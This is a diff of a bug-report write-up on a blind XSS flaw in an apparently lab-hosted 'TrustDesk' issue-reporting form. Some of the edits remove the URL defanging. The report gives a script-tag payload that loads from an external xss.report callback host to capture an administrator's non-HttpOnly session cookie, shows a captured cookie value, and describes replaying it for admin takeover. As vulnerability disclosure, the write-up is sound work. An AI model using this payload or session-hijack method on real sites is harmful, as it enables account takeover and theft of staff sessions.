@@ -2,7 +2,7 @@
 Blind XSS - TrustDesk
 
 ## Description
-**Affected URL:** https://trustdesk[.]pwnedbox.site/
+**Affected URL:** https://trustdesk.pwnedbox.site/
 
 **Affected Parameter / Field:** `Report title`, `Reported URL`, `What happened?`, and `Evidence & context` (Issue Reporting Form)  
 
@@ -13,10 +13,10 @@ A **Blind Cross-Site Scripting (XSS)** vulnerability exists across multiple inpu
 Because the `PHPSESSID` session cookie lacks the `HttpOnly` flag and the application fails to sanitize HTML tags or enforce a Content Security Policy, an unauthenticated attacker can inject an external script payload (`<sCRipT src=...>`) that executes automatically when a staff member or administrator reviews the case—exfiltrating the administrator's session cookie and enabling **full administrative account takeover**.
 
 ## Steps to Reproduce
-1. Navigate to `https://trustdesk[.]pwnedbox.site/report.php`, fill in valid details for **Username / profile** and **Your email**, enter `'"><sCRipT src="https://xss[.]report/c/{account_name}"></sCRipT>` into **Report title**, **Reported URL**, **What happened?**, and **Evidence & context**, and click **Submit report**.
+1. Navigate to `https://trustdesk.pwnedbox.site/report.php`, fill in valid details for **Username / profile** and **Your email**, enter `'"><sCRipT src="https://xss.report/c/{account_name}"></sCRipT>` into **Report title**, **Reported URL**, **What happened?**, and **Evidence & context**, and click **Submit report**.
 2. Log in to the staff/admin portal (`https://trustdesk[.]pwnedbox.site/admin/login.php`) and open the submitted case in the **Review queue** (`/admin/view.php?id=1`).
 3. Observe on `xss[.]report` that the Blind XSS callback fires immediately, capturing the admin URL, screenshot, and non-`HttpOnly` `PHPSESSID` cookie (`d0a6690691edbeaac1752e6305c01ab4`).
-4. In an unauthenticated browser session, replace the `PHPSESSID` cookie value via DevTools (`Application -> Cookies`) with the captured admin `PHPSESSID` and navigate to `https://trustdesk[.]pwnedbox.site/admin/index.php` to confirm full administrative access.
+4. In an unauthenticated browser session, replace the `PHPSESSID` cookie value via DevTools (`Application -> Cookies`) with the captured admin `PHPSESSID` and navigate to `https://trustdesk.pwnedbox.site/admin/index.php` to confirm full administrative access.
 
 ## POC (Proof of Concept)
 **1. Submit report form with payload in input fields**
